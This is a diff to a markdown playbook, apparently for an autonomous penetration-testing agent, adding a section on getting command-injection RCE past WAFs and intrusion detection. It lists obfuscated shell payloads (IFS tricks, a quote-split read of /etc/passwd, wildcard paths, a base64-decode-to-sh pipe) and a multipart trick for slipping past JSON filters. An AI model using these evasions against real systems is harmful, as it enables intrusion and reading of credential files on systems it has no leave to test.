@@ -120,7 +120,39 @@ Verify using `verify_canary_or_math` on the reflected arithmetic canary.
 
 ---
 
-## 3. Defense Evasion & Environment Nuances
+## 3. Autonomous Metis Tool Orchestration for RCE in Mature Programs
+
+In enterprise targets, command injection is heavily filtered by edge WAFs and host-level intrusion detection systems. Autonomous agents must systematically invoke mutation engines and format transmutation.
+
+### 1. Autonomous WAF Evasion Engine
+When `repeat_request` returns `blocked_by_waf: true` or a `403 Forbidden` response from an edge WAF:
+- Immediately invoke `generate_waf_evasion_variants`:
+  ```json
+  generate_waf_evasion_variants(
+    payload="; echo 7937984423 ;",
+    vulnerability_type="rce"
+  )
+  ```
+- Replay the returned evasion variants via `repeat_request`:
+  - **Internal Field Separator (IFS)**: `echo$IFS$((94817*83719))`
+  - **Bash Brace Expansion**: `{echo,7937984423}`
+  - **Quote Concatenation**: `c'a't$IFS/e't'c/p'a's's'w'd` or `w"h"o"a"m"i`
+  - **Wildcard Path Expansion**: `/???/??t$IFS/???/p??s??`
+  - **Base64 Pipeline Wrapper**: `echo$IFS<base64>|base64$IFS-d|sh`
+
+### 2. HTTP Zonal Transmutation
+- When command payloads inside JSON parameters are blocked by edge gateway inspection:
+  - Call `repeat_request(request_id, modifications={"transmute_zone": "multipart"})`.
+  - Transmuting the payload into multipart boundaries bypasses JSON regex filters on edge firewalls while still reaching backend process invocations.
+
+### 3. Non-Destructive Mathematical & Timing Proof
+- Output-visible proof: Validate using `verify_canary_or_math(response_body, expr="94817*83719", expected_result="7937984423")`.
+- Blind execution: Validate using `verify_timing_differential(baseline_latencies=[...], sleep_latency=..., control_latency=...)`.
+- The Metis report generator will automatically generate a standalone executable Python reproduction script (`pocs/{id}_poc.py`) based on the attached Caido `http_exchange_ids`.
+
+---
+
+## 4. Defense Evasion & Environment Nuances
 
 ### Filter Bypasses
 - **Whitespace Filters**: Use `$IFS`, `${IFS}`, tabs (`%09`), or redirection operators (`<`, `>`).
